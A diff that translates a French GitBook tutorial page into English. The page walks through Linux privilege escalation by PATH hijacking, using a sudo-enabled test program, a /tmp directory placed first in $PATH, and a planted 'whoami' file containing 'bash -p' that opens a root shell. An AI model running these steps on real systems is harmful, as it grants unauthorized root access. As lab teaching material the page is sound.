@@ -2,9 +2,9 @@
 icon: route
 ---
 
-# Détournement du PATH (test.c) - Élévation de privilèges Linux
+# PATH Hijacking (test.c) - Linux Privilege Escalation
 
-Créez un fichier dans le répertoire **/tmp/test.c** avec le contenu suivant :
+Create a file in the **/tmp/test.c** directory with the following content:
 
 ```c
 #include <stdio.h>
@@ -19,7 +19,7 @@ int main(){
 }
 ```
 
-Compilez le script avec **`gcc`** et créez le fichier test avec l'option **`-o`** en lui donnant des permissions Sudoers:
+Compile the script with **`gcc`** and create the test file with **`-o`** by giving it sudoers permissions:
 
 ```bash
 gcc test -o test
@@ -27,27 +27,27 @@ gcc test -o test
 
 <figure><img src="../../.gitbook/assets/Pasted image 20231122231237.png" alt="" width="563"><figcaption></figcaption></figure>
 
-Si vous exécutez le script et filtrez par "whoami", vous remarquerez qu'il l'exécute d'abord avec le chemin absolu, puis de manière **relative**. Cela constitue une grave erreur si nous **modifions le $PATH** :
+If you run the script and filter by "whoami", you will notice that it executes it first with the absolute path, then in **relative**. This is a serious error if we **amend the $PATH**:
 
 <figure><img src="../../.gitbook/assets/Pasted image 20231122231714.png" alt="" width="563"><figcaption></figcaption></figure>
 
-Modifiez le **$PATH** et la priorité est accordée au chemin /tmp :
+Change **$PATH** and priority is given to /tmp path:
 
 <div data-full-width="true"><figure><img src="../../.gitbook/assets/Pasted image 20231122231954.png" alt="" width="563"><figcaption></figcaption></figure></div>
 
-Ensuite, **créez dans le répertoire tmp** le fichier suivant :
+Next, **create the following file in the tmp** directory:
 
 ```bash
 touch whoami
 chmod +x whoami
 ```
 
-**Insérez** le contenu suivant dans le fichier :
+**Insert** the following content in the file:
 
 ```bash
 bash -p
 ```
 
-Exécutez à nouveau le **script test** et grâce au $PATH, obtenez un accès à Bash en tant **qu'utilisateur root** :
+Run the **script test** again and with the $PATH, get access to Bash as a **root user**:
 
 <figure><img src="../../.gitbook/assets/Pasted image 20231122232625.png" alt="" width="563"><figcaption></figcaption></figure>
